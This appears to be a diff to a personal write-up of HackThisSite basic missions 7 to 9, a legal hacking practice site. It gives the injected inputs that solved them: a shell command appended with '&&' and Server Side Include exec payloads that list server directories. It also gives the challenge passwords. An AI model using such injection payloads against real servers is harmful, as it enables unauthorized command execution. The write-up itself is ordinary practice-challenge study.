@@ -326,6 +326,75 @@ Enter the year you wish to view and hit 'view'.
 Password:
 
 
+goto
+https://www.hackthissite.org/missions/basic/7/cal.pl
+
+
+`&& ls`
+
+
+<img width="686" alt="Screenshot 2024-02-10 at 1 30 25 PM" src="https://github.com/taylorjohn/hacking/assets/13502439/699f2b18-d3dc-4398-8336-fbc84dd5ff48">
+
+there its is hanging out in there
+
+`k1kh31b1n55h.php`
+
+
+8. **Server Side Includes (SSI). **
+
+Injection of following code to the input text field in the form :
+
+`<!--#exec cmd="ls" --> l`
+
+we in the tmp dir so we need to back out to the correct one.
+
+`<!--#exec cmd="ls ../" -->`
+
+
+<img width="1079" alt="Screenshot 2024-02-10 at 1 35 14 PM" src="https://github.com/taylorjohn/hacking/assets/13502439/431dfe8b-dda9-4574-ae39-4ab7888b9fd3">
+
+`au12ha39vc.php` so goto
+
+https://www.hackthissite.org/missions/basic/8/au12ha39vc.php
+
+
+<img width="815" alt="Screenshot 2024-02-10 at 1 38 59 PM" src="https://github.com/taylorjohn/hacking/assets/13502439/b907141e-1b67-4c3b-8017-e2123a11f980">
+
+and you get the password '4676ffe4'
+
+
+
+9.
+
+Same vulnerability can be used from previous mission however you will need to go back to mission 8 and navigate into mission 9
+
+
+`<!--#exec cmd="ls ../../9/" -->`
+
+<img width="815" alt="Screenshot 2024-02-10 at 1 48 54 PM" src="https://github.com/taylorjohn/hacking/assets/13502439/f6847525-d735-4ae4-8140-4fb1f64c3538">
+
+navigate to that url in the correct /9/ not the temp or level 8.
+
+`p91e283zc3.php` 
+
+`https://www.hackthissite.org/missions/basic/9/p91e283zc3.php`
+
+and you will see the password.
+
+<img width="815" alt="Screenshot 2024-02-10 at 1 53 19 PM" src="https://github.com/taylorjohn/hacking/assets/13502439/40285866-0f2e-48c2-ae5f-ab821d16ca68">
+
+
+`5ae99402`
+
+boom!!
+
+10.
+
+
+
+11.
+
+
 
 
 ## Realistic Missions
